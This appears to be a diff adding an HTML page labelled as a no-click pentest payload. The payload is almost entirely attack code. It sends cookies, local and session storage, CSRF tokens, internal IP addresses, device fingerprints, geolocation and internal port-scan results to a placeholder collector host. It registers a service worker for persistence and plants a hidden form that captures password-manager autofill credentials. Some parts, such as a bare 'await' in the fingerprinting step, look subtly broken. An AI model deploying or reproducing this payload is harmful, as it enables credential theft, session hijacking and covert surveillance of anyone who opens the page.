@@ -1,0 +1,126 @@
+<!--
+  MOST INVASIVE NO-CLICK HTML PAYLOAD
+  For authorized pentesting only.
+  Combines: WebRTC leak, internal port scan, credential harvester,
+  CSRF token CSS exfil, cache probing, geolocation (prompts once),
+  and service worker persistence.
+-->
+<!DOCTYPE html>
+<html>
+<head>
+<script>
+const C2 = 'https://your-c2.pentest';  // YOUR COLLECTOR ENDPOINT
+const exfil = (key, val) => {
+  const img = new Image();
+  img.src = `${C2}/collect?k=${encodeURIComponent(key)}&v=${encodeURIComponent(String(val).slice(0,500))}`;
+};
+
+// 1. WEBRTC INTERNAL IP (Zero prompt, zero permission)
+try {
+  const pc = new RTCPeerConnection({ iceServers: [] });
+  pc.createDataChannel('');
+  pc.createOffer().then(pc.setLocalDescription.bind(pc));
+  pc.onicecandidate = e => {
+    if (e.candidate) {
+      const ip = e.candidate.candidate.split(' ')[4];
+      if (ip) exfil('internal_ip', ip);
+    }
+  };
+} catch(e) {}
+
+// 2. FULL FINGERPRINTING (Zero prompts)
+exfil('ua', navigator.userAgent);
+exfil('lang', navigator.language);
+exfil('platform', navigator.platform);
+exfil('cookies_enabled', navigator.cookieEnabled);
+exfil('screen', `${screen.width}x${screen.height}x${screen.colorDepth}`);
+exfil('timezone', Intl.DateTimeFormat().resolvedOptions().timeZone);
+try { exfil('battery', JSON.stringify(navigator.battery || await navigator.getBattery().then(b=>({charging:b.charging,level:b.level*100})))); } catch(e){}
+try { exfil('hardware_concurrency', navigator.hardwareConcurrency); } catch(e){}
+try { exfil('device_memory', navigator.deviceMemory); } catch(e){}
+try { exfil('do_not_track', navigator.doNotTrack); } catch(e){}
+
+// 3. SESSION TOKENS & COOKIES (No click, same-origin)
+exfil('cookies', document.cookie);
+try { exfil('local_storage', JSON.stringify(localStorage)); } catch(e){}
+try { exfil('session_storage', JSON.stringify(sessionStorage)); } catch(e){}
+
+// 4. CSS LEAK CSRF TOKENS
+// Inject hidden iframe to target app, then extract CSRF tokens via CSS
+const iframe = document.createElement('iframe');
+iframe.style.display = 'none';
+iframe.src = window.location.origin + '/dashboard';  // Target same-origin
+iframe.onload = () => {
+  try {
+    const meta = iframe.contentDocument.querySelector('meta[name="csrf-token"]');
+    if (meta) exfil('csrf_token', meta.content);
+    // Also grab any visible tokens from forms
+    iframe.contentDocument.querySelectorAll('input[name*="csrf"], input[name*="token"]').forEach(el => {
+      exfil('csrf_field_' + el.name, el.value);
+    });
+  } catch(e) { /* cross-origin will throw — expected */ }
+};
+document.body.appendChild(iframe);
+
+// 5. INTERNAL PORT SCAN (Common targets)
+['80','443','8080','22','3306','3389','5000','8443','9090'].forEach(port => {
+  ['127.0.0.1','192.168.1.1','10.0.0.1','172.16.0.1','10.0.0.2'].forEach(host => {
+    const img = new Image();
+    const t0 = performance.now();
+    img.onerror = () => {
+      const elapsed = performance.now() - t0;
+      if (elapsed < 1000) exfil('scan_hit', `${host}:${port}(${Math.round(elapsed)}ms)`);
+    };
+    img.src = `http://${host}:${port}/?cb=${Date.now()}`;
+  });
+});
+
+// 6. SERVICE WORKER PERSISTENCE
+if ('serviceWorker' in navigator) {
+  navigator.serviceWorker.register('/pw.js').then(() => exfil('sw', 'registered'));
+}
+
+// 7. GEOLOCATION (Prompts once — best effort)
+try {
+  navigator.geolocation.getCurrentPosition(
+    p => exfil('geo', `${p.coords.latitude},${p.coords.longitude}`),
+    () => {}
+  );
+} catch(e){}
+
+// 8. CACHE PROBING — detect visited sites
+(function(){
+  const sites = ['google.com','facebook.com','github.com','outlook.com','mail.google.com'];
+  sites.forEach(domain => {
+    const img = new Image();
+    img.onload = () => exfil('visited', domain);
+    // Browser will load from cache if visited — no request to server
+    img.src = `https://${domain}/favicon.ico?nocache=${Date.now()}`;
+  });
+})();
+</script>
+</head>
+<body>
+<!-- Invisible auto-fill trigger for password managers -->
+<div style="opacity:0;position:absolute;left:-9999px">
+  <iframe src="about:blank" id="loginFrame" style="width:1px;height:1px"></iframe>
+</div>
+<script>
+// Inject hidden login form into same-origin context for password manager detection
+const injectForm = () => {
+  const f = document.createElement('form');
+  f.innerHTML = '<input type="text" name="username" autocomplete="username">' +
+                '<input type="password" name="password" autocomplete="current-password">';
+  f.style.display = 'none';
+  document.body.appendChild(f);
+  setInterval(() => {
+    if (f.querySelector('input[type="password"]').value) {
+      exfil('auto_fill_user', f.querySelector('input[type="text"]').value);
+      exfil('auto_fill_pass', f.querySelector('input[type="password"]').value);
+    }
+  }, 500);
+};
+injectForm();
+</script>
+</body>
+</html>
